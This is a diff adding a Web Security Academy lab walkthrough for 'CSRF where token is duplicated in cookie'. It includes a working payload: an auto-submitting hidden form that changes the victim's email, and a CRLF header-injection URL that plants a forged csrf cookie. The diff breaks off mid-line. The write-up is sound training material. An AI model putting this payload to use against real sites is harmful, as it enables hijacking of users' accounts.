@@ -84,7 +84,25 @@
 ## Lab-5: CSRF where token is tied to non-session cookie
 ### Soln:
 **-> Login with the given creds and open my account and go to the exploit server** <br>
-**-> Now inspect that page in burp and check for the html template for the email section** <br>
+**-> Now inspect that page in burp and check for the html template for the email section** <br><br>
+
+## Lab-6: CSRF where token is duplicated in cookie
+### Soln:
+**-> Login with the given creds and open my account and go to the exploit server** <br>
+**-> Now inspect that page in burp and check for the html template for the email** <br>
+**-> As this lab CSRF where token is duplicated in cookie involves that some applications do not maintain any server-side record of tokens that have been issued, but instead duplicate each token within a cookie and a request parameter. When the subsequent request is validated, the application simply verifies that the token submitted in the request parameter matches the value submitted in the cookie.** <br>
+**-> It mean that we need to find the request parameter and then set the cookie parameter inorder to send the csrf into it** <br>
+<img width="1262" height="537" alt="image" src="https://github.com/user-attachments/assets/750ab26d-14dc-4123-afed-0dffd9959b73" /><br>
+**-> There is a search param and tried texting hobbie and then inspected that in the burp and in response cookies i found that whatever the input in search is stored in set-cookie... which mean that we can now give craft a request with the search param by mentioning the set-cookie while inserting the csrf token in it** <br>
+```
+<form action="https://0afd000f048b92e3809f03a600fe0078.web-security-academy.net/my-account/change-email" method="POST">
+      <input type="hidden" name="email" value="dfdfatergegeh@gmail.com">
+      <input type="hidden" name="csrf" value="honeuZS1AT7kcoG6up9JjZNK67pV7wio">
+    </form>
+<img src="https://0afd000f048b92e3809f03a600fe0078.web-security-academy.net/?search=test%0d%0aSet-Cookie:%20csrf=honeuZS1AT7kcoG6up9JjZNK67pV7wio%3b%20SameSite=None"
+      onerror="document.forms[0].submit()">
+  ```
+**-> 
 
 
 
